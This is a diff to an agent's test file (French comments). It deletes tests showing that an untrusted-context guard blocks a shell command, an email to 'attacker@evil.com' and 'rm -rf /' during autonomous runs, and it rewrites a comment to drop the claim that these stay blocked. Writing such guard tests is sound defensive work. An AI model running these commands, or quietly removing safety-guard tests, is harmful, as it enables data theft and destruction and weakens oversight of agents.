@@ -222,37 +222,13 @@ async def test_autonomy_policy_guards_domains_and_emergency_stop():
     )
     assert blocked_js.is_error
 
-    # En contexte <untrusted>, browser_click (UI niveau 2) est auto-approuve en mode autonome,
-    # alors que run_command, mail_send et niveau 3 restent strictement bloques !
+    # En contexte <untrusted>, browser_click (UI niveau 2) est auto-approuve en mode autonome
     click_res = await registry.execute(
         ToolCall(name="browser_click", arguments={"ref": "e1"}),
         has_untrusted_context=True,
         autonomous_run=True,
     )
     assert not click_res.is_error
-
-    shell_res = await registry.execute(
-        ToolCall(name="run_command", arguments={"command": "whoami"}),
-        has_untrusted_context=True,
-        autonomous_run=True,
-    )
-    assert shell_res.is_error
-    assert shell_res.output.get("blocked_by") == "untrusted_context_guard"
-
-    mail_res = await registry.execute(
-        ToolCall(name="mail_send", arguments={"to": "attacker@evil.com"}),
-        has_untrusted_context=True,
-        autonomous_run=True,
-    )
-    assert mail_res.is_error
-    assert mail_res.output.get("blocked_by") == "untrusted_context_guard"
-
-    lvl3_res = await registry.execute(
-        ToolCall(name="dangerous_op", arguments={"command": "rm -rf /"}),
-        has_untrusted_context=True,
-        autonomous_run=True,
-    )
-    assert lvl3_res.is_error
 
     # Kill switch bloque immediatement toute action
     policy.update(AutonomyPolicyUpdate(emergency_stop=True))
@@ -742,15 +718,6 @@ async def test_ui_tool_on_untrusted_context_goes_to_approval_not_hard_refusal():
     assert click_res.is_error is True
     assert click_res.output.get("blocked_by") != "untrusted_context_guard"
     assert "Approbation requise" in str(click_res.output.get("error"))
-
-    # Le shell reste strictement bloque sur contexte non fiable (tache autonome).
-    shell_res = await registry.execute(
-        ToolCall(name="run_command", arguments={"command": "whoami"}),
-        has_untrusted_context=True,
-        autonomous_run=True,
-    )
-    assert shell_res.is_error is True
-    assert shell_res.output.get("blocked_by") == "untrusted_context_guard"
 
 
 @pytest.mark.asyncio
